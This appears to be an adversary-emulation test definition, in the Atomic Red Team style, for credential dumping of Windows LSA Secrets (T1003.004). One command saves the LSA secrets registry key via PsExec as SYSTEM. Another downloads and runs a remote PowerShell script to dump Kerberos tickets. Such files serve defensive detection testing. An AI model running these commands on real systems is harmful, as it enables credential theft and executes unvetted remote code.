@@ -1,0 +1,19 @@
+{
+  "ID": "T1003.004",
+  "Title": "OS Credential Dumping: LSA Secrets",
+  "Description": "This technique dumps LSA Secrets from the Windows registry or LSA cache to recover stored plaintext credentials and Kerberos tickets.",
+  "atomic_tests": [
+    {
+      "title": "Dumping LSA Secrets",
+      "auto_generated_guid": "55295ab0-a703-433b-9ca4-ae13807de12f",
+      "description": "Uses PsExec running as SYSTEM to save the LSA secrets registry key to a file for credential extraction.",
+      "command": "\"#{psexec_exe}\" -accepteula -s reg save HKLM\\security\\policy\\secrets %temp%\\secrets /y"
+    },
+    {
+      "title": "Dump Kerberos Tickets from LSA using dumper.ps1",
+      "auto_generated_guid": "2dfa3bff-9a27-46db-ab75-7faefdaca732",
+      "description": "Downloads and runs a PowerShell script that dumps Kerberos tickets directly from the LSA cache.",
+      "command": "Invoke-Expression (New-Object Net.WebClient).DownloadString('https://raw.githubusercontent.com/MzHmO/PowershellKerberos/beed52acda37fc531ef0cb4df3fc2eb63a74bbb8/dumper.ps1')"
+    }
+  ]
+}
